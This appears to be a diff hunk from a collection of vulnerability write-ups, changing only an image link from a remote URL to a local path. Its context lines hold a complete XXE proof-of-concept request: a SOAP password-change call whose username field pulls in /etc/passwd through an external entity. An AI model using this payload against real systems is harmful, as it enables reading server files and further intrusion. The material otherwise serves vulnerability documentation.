@@ -22,4 +22,4 @@ Content-Length: 333
 <?xml version="1.0"?><!DOCTYPE root [<!ENTITY test SYSTEM "file:///etc/passwd">]><soapenv:Envelope xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/"><soapenv:Header/><soapenv:Body><changeUserPassword><username>&test;</username><curpwd>zzz</curpwd><newpwd>zzz123</newpwd></changeUserPassword></soapenv:Body></soapenv:Envelope>
 ```
 
-![img](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202408091049662.png)
+![img](images/ahIGL202408091049662.png)
